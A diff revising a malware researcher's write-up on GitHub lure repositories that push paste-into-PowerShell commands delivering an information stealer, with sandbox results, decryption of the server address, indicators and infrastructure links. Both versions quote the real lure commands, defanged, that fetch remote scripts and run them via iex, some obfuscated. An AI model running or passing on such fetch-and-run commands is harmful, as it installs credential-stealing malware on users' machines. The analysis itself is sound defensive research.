@@ -4,228 +4,222 @@ Category: infrastructure-setup-patterns
 Published: 2026-11-20  
 Write-up: https://github.com/scoope3/groundwork/tree/main/cases/windows-defender-cc-lure-repos
 
-The attack in this case usually starts with one line to paste into PowerShell, given in the README of a GitHub repository that seems to offer a free copy of paid software. On the devtools8[.]lol chain, which I sent to the public Triage sandbox, that line fetched a loader script that used curl to download a password-protected archive and an unpacker and then started a program from the archive, and the whole chain took about ten seconds in the sandbox run. Going by a static read of its code, I take that program to be an information stealer built to take browser logins and cookies, wallet data, password-manager data and the folders where developers keep keys and passwords.
+A GitHub page seems to offer a free copy of paid software and asks you to paste one line into PowerShell. On the devtools8[.]lol chain, which I followed most closely, that line starts a loader script, the loader downloads an archive and an unpacker, and in the sandbox a program from the archive started about six seconds after the loader. Going by a static read of its code, I take that program to be an information stealer built to take browser logins and cookies, wallet data, password-manager data and the folders where developers keep keys and passwords.
+
+About 600 lure repositories are in the indicator file, and their commands name about a dozen hosts. The drawing shows the devtools8[.]lol chain, and the program of one other chain, quickrun31[.]cc, was also read. For six of the hosts, windows-defender[.]cc among them, I never retrieved the script, so what those lures deliver was not verified. Public scans hold copies of the script for two of them, power-shell[.]cc and ps-ps[.]cc (see Links).
+
+![hand\-drawn diagram from a github readme to the visitor\'s computer and two servers and then dashed lines to three places that hide the server address](images/0ad10a8cc030.png)
+
+*The devtools8\[\.\]lol chain\. The sandbox run started at the loader and showed steps 3 and 4\. Dashed parts were read from the code*
 
 ## The lure
 
-The README names a commercial product and calls itself a "pre-activated, free setup", yet the lure in the first screenshot below holds none of that software. It has one file and one commit, and its topic tags are stuffed with search phrases. Further down, the page asks you to paste one line into PowerShell, and on a windows-defender[.]cc lure that line reads as below, defanged.
+I found these repositories in November and December 2026, and this is the README of the devtools8[.]lol lure.
+
+![readme of a fake pdf program with a powershell command and four specification lines and a paragraph about pausing real\-time protection marked](images/ffbbe81ad744.png)
+
+*The devtools8\[\.\]lol lure on 2026\-11\-30\. \(1\) The command\. \(2\) The request to pause the antivirus\. \(3\) Four stock labels\. The host is not defanged\, don\'t open it*
+
+The troubleshooting part tells you to pause real-time antivirus protection and run the setup again. The windows-defender[.]cc lures read for this case also ask for an administrator terminal, and so does the git-software[.]cc repository.
+
+The windows-defender[.]cc lure below names another product and has the same four labels, for distribution type, platform, file size and "mirror sync", with some different values. It calls itself a "pre-activated, free setup" but holds none of the software. It has one file and one commit, and its topic tags are stuffed with search phrases.
+
+![github repository with its single readme file and a long column of topic tags and four specification lines marked](images/5e173ed35805.png)
+
+*A windows\-defender\[\.\]cc lure on 2026\-11\-30\. \(1\) The only file\. \(2\) Topic tags full of search phrases\. \(3\) The same four labels*
+
+A few lure repositories carry no command and point to the owner's GitHub Pages site. Repositories of this kind are described in [github-lure-page-hops](../github-lure-page-hops/), and for any others it is not known where the page leads.
+
+## The command
+
+These are the commands in seven example repositories, each for a different host, as captured on 2026-11-30 and defanged here:
 
 ```
+&(gal ie*) (irm devtools8[.]lol/j2sj9blzc)
 irm hxxps://windows-defender[.]cc/updater/Fix.ps1 | &(gcm i*x)
+irm "hxxps://git-software[.]cc/ps/Setup.ps1" | &(gcm i*x)
+irm hxxps://ps-ps[.]cc/powershell/Loader.ps1 | iex
+irm hxxps://power-shell[.]cc/powershell/Loader.ps1 | Invoke-Expression
+iex (irm ("monolit" + "[.]sbs"))
+iex (irm ("powershell" + "[.]lat"))
 ```
 
-The wildcard in `gcm i*x` finds PowerShell's `iex` alias, so the word never appears in the README. The devtools8[.]lol lure finds the alias by another lookup and the power-shell[.]cc ones spell the command out in full, while the monolit[.]sbs ones split the host name in two so it never appears as one string.
-
-Below the command, a troubleshooting section tells you to pause real-time antivirus protection and run the setup again. The windows-defender[.]cc lures read for this case ask for an administrator terminal, and so does the git-software[.]cc repository shown below. A few lure repositories carry no command and point to the owner's GitHub Pages site. Repositories of this kind are described in [github-lure-page-hops](../github-lure-page-hops/), and for any others it is not known where the page leads.
-
-![a lure repository on github with one readme and a star count and topic tags full of search phrases and a powershell command to paste with the host name covered](images/9abd4731fde0.png)
-
-*A lure repository on GitHub\, captured on November 20\, with red boxes and labels added and the host name in the two command lines covered*
-
-The pictures below are from 2026-11-30 and show one example lure repository for each of seven hosts. The repository for toolget2[.]lol already gave GitHub's 404 page that day. The table under Delivery hosts still counts it as online, because its last recorded status was from before that.
-
-![example lure repository page for windows\-defender\[\.\]cc](images/cdc54cac7f9e.png)
-
-*Example lure repository for windows\-defender\[\.\]cc\, captured 2026\-11\-30*
-
-![example lure repository page for power\-shell\[\.\]cc](images/4bf5484e0af2.png)
-
-*Example lure repository for power\-shell\[\.\]cc\, captured 2026\-11\-30*
-
-![top of an example lure repository page for ps\-ps\[\.\]cc](images/b9d000832362.png)
-
-*Top of an example lure repository for ps\-ps\[\.\]cc\, captured 2026\-11\-30*
-
-![top of an example lure repository page for monolit\[\.\]sbs](images/c700975cc34a.png)
-
-*Top of an example lure repository for monolit\[\.\]sbs\, captured 2026\-11\-30*
-
-![top of an example lure repository page for powershell\[\.\]lat](images/d0ffec7af7a7.png)
-
-*Top of an example lure repository for powershell\[\.\]lat\, captured 2026\-11\-30*
-
-![example lure repository page for devtools8\[\.\]lol](images/a964ec26e4a1.png)
-
-*Example lure repository for devtools8\[\.\]lol\, captured 2026\-11\-30*
-
-![example lure repository page for git\-software\[\.\]cc](images/50aaf1422a01.png)
-
-*Example lure repository for git\-software\[\.\]cc\, captured 2026\-11\-30*
+All of them download a text with `irm` and run it as PowerShell with `iex`. The wildcards in `gcm i*x` and `gal ie*` find the `iex` alias, so the word never appears in those two forms. The last two split the host name in two, so it never appears as one string.
 
 ## The attack
 
-On the tested hosts, the pasted command fetched a PowerShell loader script. The public Triage sandbox ran the devtools8[.]lol loader on Windows 10 and Windows 11, and both runs show the same steps in the same order.
+I sent the loader script from devtools8[.]lol, retrieved on 2026-11-18, to the public Triage sandbox. It ran on Windows 10 and Windows 11, and both runs show the same steps in the same order. The runs start at the script, not at the README command. This is the process list of the Windows 10 run.
 
-On Windows 10, PowerShell ran the loader, and curl then downloaded a password-protected archive and an unpacker from toolget2[.]lol. The unpacker opened the archive with its password into a folder under `%LOCALAPPDATA%`. The program from the archive started at about 6.3 seconds and exited at about 10.1 seconds, and from the start of the loader to the end of that program took about ten seconds. Two further steps are known only from reading the code and were not seen in the run.
+![triage sandbox page with five processes\, powershell and two curl downloads and the unpacker and the program](images/3eb27ef393c4.png)
 
-Triage recorded no network traffic from the program and no child process, and none of its file-write or persistence signatures fired. The program's memory dumps point strongly to one of its anti-VM checks firing and sending it to a routine that sleeps a few seconds and exits, though that stays an inference.
+*Process list of the public Triage run on Windows 10\, numbered as in the text\. Archive password covered\. Don\'t open the addresses*
 
-The picture below is disassembly of that routine from a memory dump that the public sandbox saved, and the static reading takes it as the path the program follows when a check for analysis machines makes it quit. The code cuts a random number down to 0 to 7,999 and adds 2,000. The result, 2,000 to 9,999, is read as milliseconds, so a pause of 2 to 10 seconds.
+1. PowerShell runs the loader script.
+2. curl downloads a password-protected archive from toolget2[.]lol.
+3. curl downloads an unpacker from the same host.
+4. The unpacker opens the archive with its password into a folder under `%LOCALAPPDATA%`.
+5. The program from the archive starts at about 6.3 seconds and exits at about 10.1 seconds.
 
-![radare2 disassembly that works out a pause of 2\,000 to 9\,999 and then makes two unnamed calls](images/06c04ce9a8af.png)
+The loader is also written to delete the archive and the unpacker afterwards, which is known only from reading the code.
 
-*Disassembly at 0x1400274a8 in the memory dump from the public Triage run\, with no names or notes added*
+Triage recorded no network traffic from the program and no child process, and none of its file-write or persistence signatures fired. The program's memory dumps point strongly to one of its anti-VM checks firing and sending it to a routine that sleeps a few seconds and exits, though that stays an inference. This is that routine, in a memory dump the sandbox saved.
 
-The two calls that follow have no names in a memory dump. The static analysis reads the first as a sleep for that pause and the second as the exit, with its code set to 0 just before it (`xor ecx, ecx`), the code for a program that finished normally. If that reading is right, the exit code gives no sign that a check made it quit.
+![radare2 disassembly with three lines marked that turn a mixed number into a pause of 2000 to 9999](images/e452b1b35106.png)
 
-The quickrun31[.]cc and pkgsetup[.]cc chains ran in Triage in the same order. Each fetched an archive and an unpacker from the host itself and then started a program from the archive, which started svchost.exe. The quickrun31[.]cc program looks like a newer build of the same family on a static read, while the pkgsetup[.]cc program has not been read.
+*Disassembly at 0x1400274a8 in the memory dump from the public Triage run\, with the lines that work out the pause marked*
 
-The monolit[.]sbs loader was never run in a Windows sandbox, and in a Linux sandbox it stopped at its own check for Windows 10 or later. Going by an earlier read of its body, which has not been re-checked since, it takes its archive from a file-sharing link and its unpacker from a GitHub release on another machine-made account. Its archive password reads as powershell[.]lat with one letter dropped and XX in place of the dot. That unpacker release had 48 downloads in its first 17 hours, and researchers fetch these files too, so a download is not a confirmed victim.
-
-Three lures from 2026-11-17 also carry a macOS command for appget29[.]tools. In a public macOS sandbox the file it downloads profiled the machine and showed a fake "System Settings" password prompt.
-
-The scripts for ps-ps[.]cc, power-shell[.]cc, git-software[.]cc and windows-defender[.]cc were never retrieved, and those hosts served nothing or no longer resolved on 2026-11-20. Other researchers report a different chain for git-software[.]cc (HiLleywyn/ward) and for an earlier host with the same script path (Zero-winter, 2026-09-04).
+The marked lines cut a number mixed from the system uptime and the process id down to 0 to 7,999 and add 2,000, and the result is read as a pause of 2 to 10 seconds. The call and the jump after them have no names in a memory dump. The static reading takes the first as the sleep and the second as the exit, with the exit code set to 0 in between (`xor ecx, ecx`). If that is right, the exit code looks like a normal finish and gives no sign that a check made the program quit.
 
 ## The payload
 
-Going by a static read of its code, the program at the end of the devtools8[.]lol chain appears to be an information stealer, and its task-list strings suggest it can download and run further tasks. Its code checks for virtual machines, analysis tools and ten interface languages. It decrypts its server address from a value built into the program, from a telegra[.]ph page and from a Polygon smart contract, and for this build that address is meta3[.]grovestack[.]one:443.
+The program checks for virtual machines, analysis tools and ten interface languages. The tools it looks for include `x64dbg.exe`, `ida64.exe`, `ghidra.exe`, `fakenet.exe` and `joeboxcontrol.exe`. It also checks for user or computer names such as `sandbox`, `malware`, `johndoe` and `cuckoo`, which it stores only as hashes. The names given here come from trying likely ones until one matched.
 
-The program keeps 1,476 pieces of its text encrypted, and I decrypted them from memory dumps. It is built to take browser logins and cookies, data of about 90 wallet products, password-manager data, and the folders and files `.ssh`, `.aws`, `.kube` and `.env`, where developers keep keys and passwords. Its task list has the fields `action`, `dl`, `dest`, `cmdline`, `hidden` and `elevate`.
+It keeps 1,476 pieces of its text encrypted, and I decrypted them from memory dumps. They show that it is built to take browser logins and cookies, data of about 90 wallet products and password-manager data. It also looks for the places where developers keep keys and passwords, such as `.env` files and the folders `.ssh` (SSH keys), `.aws` (AWS access) and `.kube` (Kubernetes access).
 
-Among the analysis tools it looks for are `x64dbg.exe`, `ida64.exe`, `ghidra.exe`, `fakenet.exe` and `joeboxcontrol.exe`, and it also checks for user or computer names such as `sandbox`, `malware`, `johndoe` and `cuckoo`. It stores those names only as hashes, a kind of fingerprint, and the names listed here come from trying likely ones until one matched.
+![editor with eighteen lines of decrypted text where the env and ssh and aws and kube entries are marked](images/a159b498867b.png)
 
-The server address is hidden in three encrypted places, and one key opens all three to give the same address. The picture below shows the page and the contract for this build and for the second build described next. On 2026-12-09 both gave the same server as the program. Because the page and the contract sit outside the program, a changed value there could point it to a new server without a new program, though both were unchanged on 2026-11-20.
+*Part of the program\'s decrypted text\, opened in an editor\. The notes in pink were added*
 
-![terminal text for two builds\. for each one a contract value and a telegra\.ph page decrypt to the same server\.](images/1922f2fb563b.png)
+Its task list has the fields `action`, `dl`, `dest`, `cmdline`, `hidden` and `elevate`, which suggests that it can download and run further tasks.
 
-*Each build\'s Polygon value and telegra\.ph page\, read on 2026\-12\-09 and decrypted with its key\, with values shortened and no stealer server contacted*
+The server address is hidden in three encrypted places, of which one is a value inside the program, one is a telegra[.]ph page and one is a smart contract on the Polygon blockchain. One key opens all three, and for this build they give the same address. The cipher is AES-256 in CBC mode, and the first 16 bytes of each value are the starting block (IV), so CyberChef can open the value from the contract.
 
-The second build, shown as build 2026-11-19 in the picture and delivered from quickrun31[.]cc on 2026-11-20, has its own key, page and contract and decrypts its server address to log[.]travelvault[.]today:443. That the two builds are one family rests on a static reading of the code.
+![cyberchef with an aes decrypt recipe and a hexadecimal input and the server address as output](images/c50dcc1e4b81.png)
 
-The table lists the main files behind the devtools8[.]lol, monolit[.]sbs, quickrun31[.]cc and macOS chains, each with its sha256.
+*CyberChef with the value from the first build\'s contract\. \(1\) The encrypted value\. \(2\) The server address\, defanged by the recipe\. The key is covered*
+
+A second build, delivered from quickrun31[.]cc on 2026-11-20, has its own key, page and contract. That the two builds are one family rests on the static reading.
+
+| Build | Page | Contract | Server |
+|---|---|---|---|
+| First, from the devtools8[.]lol chain | telegra[.]ph/Clear-ridge-11-10 | 0x1ee6A331881102B84d2DebdD5eefd2E591a65f14 | meta3[.]grovestack[.]one:443 |
+| Second, from quickrun31[.]cc | telegra[.]ph/Canvas-grove-11-19 | 0x45a7B8fAec623508bd68be535Cc7618f283ddB48 | log[.]travelvault[.]today:443 |
+
+Because the page and the contract sit outside the program, a changed value there could point it to a new server without a new program. Those of the first build were unchanged on 2026-11-20, and on 2026-12-09 the page and the contract of each build still gave the server in the table.
+
+### Possible family
+
+I think the first build is probably a newer build of REVSTEALER, the stealer that Elastic Security Labs described on 2026-09-02, but I wouldn't call it confirmed. I paired Elastic's description with the findings of the static read row by row myself, so any bad pairing is mine.
+
+| Trait | Elastic on REVSTEALER | This sample, from the static read |
+|---|---|---|
+| Packing | VMProtect in most samples | A protector that looks like VMProtect |
+| Regional kill switch | Language and keyboard layout | Both interface languages must match. No keyboard-layout check was reported in the kill switch, though a GetKeyboardLayout call is listed under system inventory |
+| Sandbox scoring | Ten weighted checks, quits at a score of 7 | Seven scored checks with a threshold of 7, plus four hard checks |
+| Name blacklists | Compared by what Elastic calls a custom FNV-1a hash | FNV-style hash with a non-standard multiplier |
+| Polygon contract | Holds an AES-encrypted fallback server address | Holds an AES-encrypted server address |
+| telegra[.]ph page | Not mentioned | Present |
+| Chrome app-bound encryption | Bypass using a debugger and a hardware breakpoint | Strings for the app-bound key, bypass method not established |
+| End-of-file marker | A 16-byte marker triggers a prompt for a random six-character token | Checks its own last 16 bytes and, on a fixed marker, shows a "Verification" window with a random six-character code to type back |
+
+Elastic explains the marker as a watermark on raw payloads that discourages passing around unprotected copies and never triggers in packed builds. My sample is packed and doesn't end in the marker, so the static read infers that no window appeared in the sandbox run. That would fit if this is the same family, but the purpose is unconfirmed for my sample. Elastic's public YARA file didn't match the unpacked image or the packed file either. Four of its five rules are written for REVSTEALER's add-on modules, and the report on the read says the miss neither confirms nor excludes the family.
+
+### Files
 
 | File | What it is | Size in bytes | sha256 |
 |---|---|---|---|
 | loader at devtools8[.]lol/j2sj9blzc | PowerShell loader script | 14,841 | fbaeb724f58c6c90c38e1af9333b265dabe6e6f78509b47a21da9f9db0db23ec |
-| loader at monolit[.]sbs | PowerShell loader script, retrieved 2026-11-18 | 4,819 | 75cae8dc8680c83a30588f24bfb2902071396117b8fd48a982f8ab8d031ecc9d |
 | 67q65idtq.rar | password-protected archive served by toolget2[.]lol | 3,286,078 | df3a3973900153a363e21385ca3394addac8d52c7547827dc334ebff75ee451b |
-| bh3xm14ke1.exe | the stealer as delivered, packed and self-signed | 3,460,200 | 9f293cda819b74342bb598291010ee02a96af71eb2dabc7ab4c94edea21afa9c |
+| bh3xm14ke1.exe | the first build as delivered, packed and self-signed | 3,460,200 | 9f293cda819b74342bb598291010ee02a96af71eb2dabc7ab4c94edea21afa9c |
+| l1d2va.rar | password-protected archive served by quickrun31[.]cc on 2026-11-20 | not recorded | 8a826a8d766d2fe7b0106e9435f319d8db02178a93a74cbdfa43c9094bf0c334 |
 | pt12owjk2s.exe | the second build as delivered from quickrun31[.]cc, packed | 2,622,928 | 9974033ff14688dba81c1e48a8cf0d4237815ea4c185c8a09fe584812457b576 |
-| l1d2va.rar | its archive as served on 2026-11-20 | not recorded | 8a826a8d766d2fe7b0106e9435f319d8db02178a93a74cbdfa43c9094bf0c334 |
+| loader at monolit[.]sbs | PowerShell loader script, retrieved 2026-11-18 | 4,819 | 75cae8dc8680c83a30588f24bfb2902071396117b8fd48a982f8ab8d031ecc9d |
 | macOS program from appget29[.]tools | universal Mach-O, fetched and run by Triage | 811,040 | eef29c3207e463e789555d227c0aae4013cd0d457f80c157b7eb59dcce89ba6f |
 
-The unpacker the loader downloads is reported to be a genuine UnRAR build and is deliberately left out of the table. It is a stock build, so its hash is a weak indicator alone, though it is the same on all three hosts.
+The unpacker is left out on purpose because it is reported to be a genuine, stock UnRAR build and is the same on all three hosts, so its hash alone is a weak indicator.
 
-### Possible family
+## Other chains
 
-Much of the reported behaviour overlaps Elastic Security Labs' description of REVSTEALER, with differences. Elastic's public YARA rules do not match this sample, so the family is an inference. The comparison below sets Elastic Security Labs' analysis of REVSTEALER, published on 2026-09-02, against the static pass, which is a reading of the sample's code without running it. In the quoted text, "my sample" is the first build, from the devtools8[.]lol chain.
+| Host | What is known |
+|---|---|
+| quickrun31[.]cc | Ran in Triage in the same order. Archive and unpacker came from the host itself, and the program started svchost.exe. On a static read the program looks like a newer build of the same family |
+| pkgsetup[.]cc | Ran in Triage with the same steps, svchost.exe included. The program has not been read |
+| monolit[.]sbs | The loader was never run in a Windows sandbox, and in a Linux sandbox it stopped at its own check for Windows 10 or later. An earlier read of its body, not re-checked since, says it takes its archive from a file-sharing link and its unpacker from a GitHub release on another machine-made account. The archive password reads as powershell[.]lat with one letter dropped and XX in place of the dot |
+| pkgload2[.]tools | The script was retrieved once and is written to download an archive from the same host. The archive was not retrieved, so what it installs is not known |
+| appget29[.]tools | Appears only as the second, macOS command in at least five quickrun31[.]cc lures. Three lures with this command are from 2026-11-17. In a public macOS sandbox the file profiled the machine and showed a fake "System Settings" password prompt |
+| ps-ps[.]cc, git-software[.]cc, windows-defender[.]cc, powershell[.]lat | Scripts never retrieved. The names did not resolve on 2026-11-20 |
+| power-shell[.]cc | Script never retrieved. On 2026-11-20 the command went to Triage and the host returned nothing |
+| fastpkg64[.]cc | Named in the command of a README created on 2026-11-26. Nothing was retrieved |
+| bloodcheats[.]biz | Linked by four READMEs on 2026-12-01, outside a command. Its front page is a storefront for game cheats with Download buttons. No archive or program file was requested while it loaded, and none was retrieved |
 
-The text below is quoted verbatim from the blog post.
-
-> The oddest thing in my sample is a check of its own last 16 bytes for a fixed marker, which would bring up a window titled "Verification" with a random six-character code to type back. Because the file as delivered doesn't end in that marker, the static pass infers that no window appeared in the sandbox run. Elastic describes the same thing in REVSTEALER, as a watermark at the end of raw payloads, and says it discourages passing around unprotected copies and never triggers in packed builds. That would fit my packed sample if this is the same family, though for my sample the purpose is unconfirmed.
->
-> I paired Elastic's description with the static pass's findings row by row myself, so any bad pairing is mine.
->
-> | trait | Elastic on REVSTEALER | this sample, per the static pass |
-> |---|---|---|
-> | packing | VMProtect in most samples | a protector that looks like VMProtect |
-> | regional kill switch | language and keyboard layout | both interface languages must match, and no keyboard-layout check was reported in the kill switch (a GetKeyboardLayout call is listed, under system inventory) |
-> | sandbox scoring | ten weighted checks, quits at a score of 7 | seven scored checks with a threshold of 7, plus four hard checks |
-> | name blacklists | compared by what Elastic calls a custom FNV-1a hash | FNV-style hash with a non-standard multiplier |
-> | Polygon contract | holds an AES-encrypted fallback server address | holds an AES-encrypted server address |
-> | telegra[.]ph dead drop | not mentioned | present |
-> | Chrome app-bound encryption | bypass using a debugger and a hardware breakpoint | strings for the app-bound key, bypass method not established |
-> | end-of-file marker | 16-byte marker triggers a prompt for a random six-character token | checks its own last 16 bytes and, on a fixed marker, shows a "Verification" window with a six-character code to type back |
->
-> Going by how much of that table lines up, I think this is probably a newer REVSTEALER build, but I wouldn't call it confirmed. When the static pass ran Elastic's public YARA file (5 rules with 14 strings, four of the five written for REVSTEALER's add-on modules) against the unpacked image and the packed file, it got no match. Its own report says the miss neither confirms nor excludes the family.
-
-A sibling build from the same download host was analysed first by Ethan Kawley (GitHub repository Ethan-Ka/toolget2-malware-analysis, 2026-11-03). Its contract comes from the wallet described under Infrastructure, and its server is listed in `indicators.csv` as a third-party report. Kawley calls the family of his build unconfirmed and treats REVSTEALER as a low-to-medium-confidence lead, noting that the contract in Elastic's report was created by a different wallet.
+Others had written up these lures earlier. The researcher Zero-winter described fake cracked-software repositories with bought stars on 2026-09-04, and a daily trending-repository scanner (wenxiu216/github-scout) printed lure READMEs from this campaign from 2026-10-05. Zero-winter reports a different chain for an earlier host with the same script path as ps-ps[.]cc and power-shell[.]cc, and HiLleywyn/ward reports one for git-software[.]cc.
 
 ## Infrastructure
 
-### Delivery hosts
+### Hosts
 
-Each command lure names a delivery host, and some also carry a macOS command for a second host, appget29[.]tools in at least five quickrun31[.]cc lures and pkgload2[.]tools in lures for pkgsetup[.]cc. The table shows the hosts as of 2026-11-30, and about 600 lure repositories are listed in this case's indicator file. Of those added on 2026-12-24, 78 are forks, whose owners may only have copied a lure.
+The counts are as of 2026-11-30, and some of the counted repositories are not in `indicators.csv`. The earliest date is the first commit where it is known and the last push otherwise. The online column counts only repositories whose status is known, and the last column gives the day a copy of the loader script was retrieved, or was fetched in a Triage run.
 
-The earliest date is the first commit where it is known and the last push otherwise. For monolit[.]sbs it is the first lure content in repositories that name it now, because some of them named powershell[.]lat until 2026-11-11. The online column gives how many of a host's repositories were online when last checked, out of those whose status is known. The last column says whether a copy of the loader script was retrieved. Some of the repositories the table counts are not in `indicators.csv`.
+| Host | Registered | Registrar | Repos | Earliest | Last known online | Loader |
+|---|---|---|---|---|---|---|
+| ps-ps[.]cc | 2026-09-28 | NiceNIC | 206 | 2026-10-01 | 203 of 206 | no |
+| monolit[.]sbs | 2026-11-11 | Hosting Concepts | 139 | 2026-10-30 | 76 of 136 | 2026-11-18 |
+| quickrun31[.]cc | 2026-11-10 | Dynadot | 35 | 2026-11-12 | 0 of 35 | in Triage, 2026-11-20 |
+| power-shell[.]cc | 2026-10-14 | NiceNIC | 34 | 2026-10-18 | 34 of 34 | no |
+| windows-defender[.]cc | 2026-11-04 | NiceNIC | 23 | 2026-11-08 | 7 of 23 | no |
+| pkgload2[.]tools | 2026-11-22 | Dynadot | 3 | not known | not known | 2026-11-26 |
+| fastpkg64[.]cc | 2026-11-25 | Dynadot | 3 | not known | not known | no |
+| devtools8[.]lol | 2026-10-10 | Dynadot | 1 | 2026-11-06 | 1 of 1 | 2026-11-18 |
+| powershell[.]lat | 2026-10-26 | NameSilo | 1 | 2026-11-01 | 1 of 1 | no |
+| git-software[.]cc | 2026-10-28 | NiceNIC | 1 | 2026-11-04 | 1 of 1 | no |
+| pkgsetup[.]cc | 2026-11-18 | Dynadot | 1 | 2026-11-21 | 0 of 1 | 2026-11-26 |
+| toolget2[.]lol | 2026-11-02 | Dynadot | 1 | 2026-11-03 | 1 of 1 | no |
+| appget29[.]tools | 2026-11-15 | Dynadot | 0 | not known | not known | in Triage, 2026-11-20 |
 
-| Host | Repos | Earliest (first commit, else push) | Last known online, as of 2026-11-30 | Loader script |
-|---|---|---|---|---|
-| ps-ps[.]cc | 206 | 2026-10-01 | 203 of 206 | no |
-| monolit[.]sbs | 139 | 2026-10-30 | 76 of 136 | retrieved 2026-11-18 |
-| quickrun31[.]cc | 35 | 2026-11-12 | 0 of 35 | no |
-| power-shell[.]cc | 34 | 2026-10-18 | 34 of 34 | no |
-| windows-defender[.]cc | 23 | 2026-11-08 | 7 of 23 | no |
-| pkgload2[.]tools | 3 | - | not known | retrieved 2026-11-26 |
-| fastpkg64[.]cc | 3 | - | not known | no |
-| devtools8[.]lol | 1 | 2026-11-06 | 1 of 1 | retrieved 2026-11-18 |
-| powershell[.]lat | 1 | 2026-11-01 | 1 of 1 | no |
-| git-software[.]cc | 1 | 2026-11-04 | 1 of 1 | no |
-| pkgsetup[.]cc | 1 | 2026-11-21 | 0 of 1 | retrieved 2026-11-26 |
-| toolget2[.]lol | 1 | 2026-11-03 | 1 of 1 | no |
-| appget29[.]tools | 0 | - | not known | no |
+The toolget2[.]lol repository already gave GitHub's 404 page on 2026-11-30, and its last recorded status is older than that. pkgload2[.]tools also appears as the macOS command in lures for pkgsetup[.]cc. For the two .tools names the public registration service gave no record on 2026-12-11.
 
-appget29[.]tools appears only as the second, macOS command in at least five quickrun31[.]cc lures.
+At least five monolit[.]sbs repositories first named powershell[.]lat and were switched on 2026-11-11, the day monolit[.]sbs was registered. Most of the monolit[.]sbs lures that were online on 2026-11-20 had their last commit on 2026-11-11, so the switch probably happened in those too. That is why the earliest date for monolit[.]sbs is older than the domain.
 
-The script at pkgload2[.]tools was retrieved once, and it is written to download an archive from the same host. That archive was not retrieved, so what it installs is not known. A lure README created on 2026-11-26 names fastpkg64[.]cc in its paste command, and nothing was retrieved from that host.
+### Links
 
-One delivery host in the indicator list, bloodcheats[.]biz, is not in the table. On 2026-12-01 the READMEs of four repositories linked to it outside a command, and its front page showed Download buttons. No archive or program file was requested while it loaded, and none was retrieved.
+Nameservers, addresses and public scans on urlscan.io link many of these hosts, and the links fall into two groups.
 
-![storefront for game cheats on bloodcheats\[\.\]biz with download buttons](images/e3fea0a28d40.png)
+![hand\-drawn board of two pairs of overlapping boxes with hosts grouped by nameservers and loader script and web page](images/b70ee8aebc42.png)
 
-*The front page of bloodcheats\[\.\]biz as a public urlscan\.io scan of 2026\-11\-27 recorded it*
+*Links found between hosts\. A link does not prove one owner\, and the boxes show only the links described in the text*
 
-At least five monolit[.]sbs repositories first named powershell[.]lat and were switched to monolit[.]sbs on 2026-11-11. Most of the monolit[.]sbs lures that were online on 2026-11-20 had their last commit on 2026-11-11, so the switch probably happened in those too.
+- **spicas[.]top nameservers.** On 2026-12-22 ps-ps[.]cc, git-software[.]cc and windows-defender[.]cc shared coral[.]spicas[.]top and harbor[.]spicas[.]top. A host in [encrypted-powershell-kit](../encrypted-powershell-kit/) used them too, and it is not known whether they belong to a provider or to the actor. Public scans from November show all three hosts on 109.238.86[.]133, which other sites may use too.
+- **Same loader script.** A public scan of 2026-09-21 recorded a loader script on trust-soft[.]cc that is the same, byte for byte, as on power-shell[.]cc and ps-ps[.]cc. The scripts trust-soft[.]cc served are described in [encrypted-powershell-kit](../encrypted-powershell-kit/).
+- **Cloudflare nameservers.** devtools8[.]lol, toolget2[.]lol, quickrun31[.]cc, pkgsetup[.]cc and fastpkg64[.]cc use the pair adaline[.]ns[.]cloudflare[.]com and drake[.]ns[.]cloudflare[.]com, and so do the two stealer servers. appget29[.]tools used the pair on 2026-11-20.
+- **Same web page.** Public scans recorded the same main document, byte for byte, on appget29[.]tools, fastpkg64[.]cc, pkgload2[.]tools and quickrun31[.]cc, and also on appkit69[.]lol, 192.162.199[.]246 and 192.162.199[.]249. The match alone does not show that the last three delivered anything. The document was also recorded on appload19[.]tools, a host of [fake-ai-plugin-clickfix](../fake-ai-plugin-clickfix/), and 192.162.199[.]249 also carried the page of pkgsetup[.]cc.
 
-### Domain records
+On 2026-12-11 eight of the fourteen names, the thirteen in the table and bloodcheats[.]biz, still answered with an address. power-shell[.]cc was on 196.251.107[.]72 and bloodcheats[.]biz on 45.128.234[.]8, and other sites may use those addresses too. By 2026-12-22 pkgsetup[.]cc, quickrun31[.]cc and powershell[.]lat were on hold at their registrars.
 
-The registration dates and registrars below are as recorded for this case. For the two .tools names the public registration service gave no record on 2026-12-11.
+### Wallet
 
-| Host | Registered | Registrar |
-|---|---|---|
-| ps-ps[.]cc | 2026-09-28 | NiceNIC |
-| monolit[.]sbs | 2026-11-11 | Hosting Concepts |
-| quickrun31[.]cc | 2026-11-10 | Dynadot |
-| power-shell[.]cc | 2026-10-14 | NiceNIC |
-| windows-defender[.]cc | 2026-11-04 | NiceNIC |
-| pkgload2[.]tools | 2026-11-22 | Dynadot |
-| fastpkg64[.]cc | 2026-11-25 | Dynadot |
-| devtools8[.]lol | 2026-10-10 | Dynadot |
-| powershell[.]lat | 2026-10-26 | NameSilo |
-| git-software[.]cc | 2026-10-28 | NiceNIC |
-| pkgsetup[.]cc | 2026-11-18 | Dynadot |
-| toolget2[.]lol | 2026-11-02 | Dynadot |
-| appget29[.]tools | 2026-11-15 | Dynadot |
+One wallet created the contracts of both builds. By 2026-11-19 it had created 185 similar contracts since 2026-10-08, on almost every day, and it went on creating them after that date.
 
-On 2026-11-20 the three hosts ps-ps[.]cc, git-software[.]cc and windows-defender[.]cc did not resolve. That same day power-shell[.]cc answered a connection with nothing, and powershell[.]lat had no such name in DNS.
+![bar chart of new contracts per day from 8 october to 19 november 2026 with two days marked](images/3d2a0977e5a8.png)
 
-On 2026-12-22 ps-ps[.]cc, git-software[.]cc and windows-defender[.]cc shared the nameservers coral[.]spicas[.]top and harbor[.]spicas[.]top, which a host in [encrypted-powershell-kit](../encrypted-powershell-kit/) also used, and whether these nameservers belong to a provider or to the actor is not known. Public scan records from November 2026 show all three on the address 109.238.86[.]133, which other sites may use too.
+*Contracts the wallet created per day up to 19 November 2026\, from the public chain record\. The days of the two builds\' contracts are orange*
 
-devtools8[.]lol, toolget2[.]lol, quickrun31[.]cc and pkgsetup[.]cc all use one Cloudflare nameserver pair. The stealer's server names meta3[.]grovestack[.]one and log[.]travelvault[.]today use that pair too. fastpkg64[.]cc has the same pair as devtools8[.]lol and toolget2[.]lol, adaline[.]ns[.]cloudflare[.]com and drake[.]ns[.]cloudflare[.]com.
+Only some of the contracts have been tied to a malware build, so it is an inference that all of them serve malware in this way. Four more builds whose contracts came from this wallet are described in [fake-desktop-app-share-links](../fake-desktop-app-share-links/).
 
